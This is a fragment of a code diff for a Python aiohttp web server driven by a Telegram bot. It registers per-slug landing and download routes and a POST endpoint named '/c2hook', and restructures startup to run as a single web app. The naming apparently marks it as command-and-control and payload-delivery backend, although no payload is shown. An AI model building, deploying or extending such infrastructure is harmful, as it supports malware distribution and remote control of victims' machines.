+        if task and not task.done():
+            task.cancel()
+            try:
+                await task
+            except (asyncio.CancelledError, Exception):
+                pass
         _save_state()
 
-    app = web.Application(client_max_size=64 * 1024 * 1024)
-    app.router.add_get(HEALTH_PATH, health)
+    app = web.Application(client_max_size=MAX_BODY_BYTES)
+    app.router.add_get("/", health)
     app.router.add_get("/l/{slug}", landing)
     app.router.add_get("/dl/{slug}", download)
-    app.router.add_post(C2_HOOK_PATH, c2hook)
-    SimpleRequestHandler(dispatcher=dp, bot=dp.bot).register(
-        app, path=WEBHOOK_PATH)
-    setup_application(app, dp, bot=dp.bot)
+    app.router.add_post("/c2hook", c2hook)
     app.on_startup.append(on_startup)
     app.on_shutdown.append(on_shutdown)
     return app
 
 
-async def main_polling(dp: Dispatcher):
-    await _restore_own_clients()
-    await dp.start_polling(dp.bot)
-
-
 def main():
     _load_state()
+    print(f"[boot] BASE_URL={BASE_URL!r} SCR_OK={SCR_OK} "
+          f"SCR_PATH={SCR_PATH!r} PORT={PORT}")
     bot = Bot(token=BOT_TOKEN,
               default=DefaultBotProperties(parse_mode=ParseMode.HTML))
     dp = Dispatcher()
     dp.message.middleware(TrackUser())
     dp.callback_query.middleware(TrackUser())
     register_handlers(dp)
-
-    if WEBHOOK_URL:
-        app = build_app(dp)
-        web.run_app(app, host="0.0.0.0", port=PORT)
-    else:
-        asyncio.run(main_polling(dp))
+    app = build_app(dp, bot)
+    web.run_app(app, host="0.0.0.0", port=PORT, print=None)
 
 
 if __name__ == "__main__":
